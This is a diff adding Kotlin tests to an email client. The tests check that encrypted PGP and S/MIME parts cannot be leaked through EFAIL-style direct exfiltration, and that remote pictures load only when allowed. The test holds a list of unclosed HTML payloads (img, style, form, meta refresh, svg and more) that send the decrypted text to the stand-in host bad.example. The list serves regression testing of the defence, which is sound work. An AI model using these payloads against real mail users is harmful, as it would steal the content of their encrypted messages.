@@ -196,6 +196,91 @@ class SignedViewTest {
         assertEquals(listOf("one@x.png", "two@x.png"), files(part("text/plain", "Two pictures")))
     }
 
+    /**
+     * What anyone on the way can put around an encrypted part, to carry off its text ("EFAIL", direct exfiltration):
+     * something left open that swallows what comes next, or a style that hides it. The same list as on Linux.
+     */
+    @Test
+    fun whatWasEncryptedCannotBeCarriedOff() {
+        val openEnds = listOf(
+            "<img src=\"https://bad.example/?",
+            "<img src='https://bad.example/?",
+            "<img src=https://bad.example/?",
+            "<a href=\"https://bad.example/?",
+            "<a href=\"https://bad.example/?q=1\">",
+            "<base href=\"https://bad.example/\">",
+            "<style>* { display: none; color: #fff } body { background: url(https://bad.example/?",
+            "<style>@import 'https://bad.example/?",
+            "<link rel=stylesheet href=\"https://bad.example/?",
+            "<form action=https://bad.example/><textarea name=q>",
+            "<form action=https://bad.example/><input type=submit><select name=q><option>",
+            "<svg><image href=\"https://bad.example/?",
+            "<svg><foreignObject><img src=\"https://bad.example/?",
+            "<meta http-equiv=refresh content=\"0;url=https://bad.example/?",
+            "<div style=\"background: url(https://bad.example/?",
+            "<table background=\"https://bad.example/?",
+            "<img srcset=\"https://bad.example/?",
+            "<video poster=\"https://bad.example/?",
+            "<iframe srcdoc=\"<img src='https://bad.example/?",
+            "<!-- ",
+            "<title>",
+            "<noscript><plaintext>",
+            "<div style='display:none;font-size:0'>",
+            "<body bgcolor=white text=white><font color=white>",
+        )
+        val secret = "SECRETWORD"
+        // The secret text has quotes of its own, that close what was left open.
+        val innerHtml = part("text/html; charset=utf-8", "<p>$secret \"quoted\" and 'quoted' </p><img src=\"https://news.example/pic.png\">")
+        val innerText = part("text/plain; charset=utf-8", "$secret \"quoted\" and 'quoted' > end")
+        fun mixed(vararg p: String) = multi("mixed", "mix-1", *p)
+        val block = crlf(PgpEngine.encrypt("$secret \"q\" 'q' >".toByteArray(), listOf(PgpEngine.encryptionKey(alice)!!), null))
+        fun p7m(inner: String) = "Content-Type: application/pkcs7-mime; smime-type=enveloped-data; name=smime.p7m\r\nContent-Transfer-Encoding: base64\r\n\r\n" +
+            Base64.getMimeEncoder().encodeToString(SmimeEngine.encrypt(inner.toByteArray(), listOf(smimeSigner.cert)))
+        val bad = mutableListOf<String>()
+        for (openEnd in openEnds) {
+            val evil = part("text/html; charset=utf-8", openEnd)
+            val close = part("text/html; charset=utf-8", "\"'></a></form></svg></textarea></style>--><p>bye</p>")
+            for ((name, mail) in listOf(
+                "HTML" to mixed(evil, encrypted(innerHtml, false), close),
+                "HTML, signed" to mixed(evil, encrypted(innerHtml, true), close),
+                "text" to mixed(evil, encrypted(innerText, false), close),
+                "inline" to mixed(part("text/plain", block), evil, close),
+                // (S/MIME counts as the message only when it is the first part. What stands outside is still put first.)
+                "S/MIME" to mixed(p7m(innerHtml), evil, close),
+                "S/MIME, signed" to mixed(p7m(smimeSigned(innerHtml)), evil, close),
+            )) {
+                val raw = "From: Bob <bob@example.org>\r\nTo: Alice <alice@example.org>\r\nMIME-Version: 1.0\r\n$mail"
+                val v = runBlocking { checker(listOf(alice, bob)).read(reader.bodyFromRaw("a", "INBOX", 1, raw.toByteArray(), null, null)) }
+                fun no(what: String) { bad += "$openEnd / $name: $what" }
+                val w = v.whole
+                val apart = w?.apart
+                if (w == null || apart == null || v.error != null) {
+                    no("nothing says that there is more: ${v.error}")
+                    continue
+                }
+                // Never anything from the internet: not by itself, not for a sender you allowed, not by a tap.
+                for (auto in listOf(false, true)) for (tapped in listOf(false, true)) if (w.remoteAllowed(auto, tapped)) no("pictures may load")
+                // The encrypted part by itself: only by a tap. With S/MIME only when a good signature shows it wasn't changed.
+                if (v.body.remoteAllowed(auto = true, tapped = false)) no("the encrypted part's pictures load by themselves")
+                if (v.body.remoteAllowed(auto = false, tapped = true) != (name != "S/MIME")) no("the encrypted part's pictures")
+                if ("bad.example" in everything(v.body)) no("shown as part of it")
+                // No page has both, and what was encrypted is there as if it stood alone.
+                if (w.html.any { secret in it && (openEnd in it || "bye" in it) }) no("in one page")
+                if (secret in "${apart.first}" || "bad.example" in "${apart.second}") no("under the wrong title")
+                val alone = v.body.html.ifEmpty { listOf(MessageReader.textPage(v.body.text!!)) }
+                if (alone.none { secret in it } || !w.html.containsAll(alone)) no("the encrypted part is hidden or drawn differently")
+            }
+        }
+        assertTrue("${bad.size} problems:\n" + bad.joinToString("\n"), bad.isEmpty())
+    }
+
+    /** Ordinary mail: as you chose, for all mail or for this sender, or by a tap. */
+    @Test
+    fun picturesOfOrdinaryMail() {
+        val b = reader.bodyFromRaw("a", "INBOX", 1, ("MIME-Version: 1.0\r\n" + part("text/html", "<img src=\"https://news.example/a.png\">")).toByteArray(), null, null)
+        assertTrue(b.hasRemoteContent && b.remoteAllowed(true, false) && b.remoteAllowed(false, true) && !b.remoteAllowed(false, false))
+    }
+
     private fun everything(b: MessageBody) = "${b.text} ${b.html} ${b.files().joinToString { it.name }}"
 
     private fun problems(known: Boolean): List<String> = buildList {
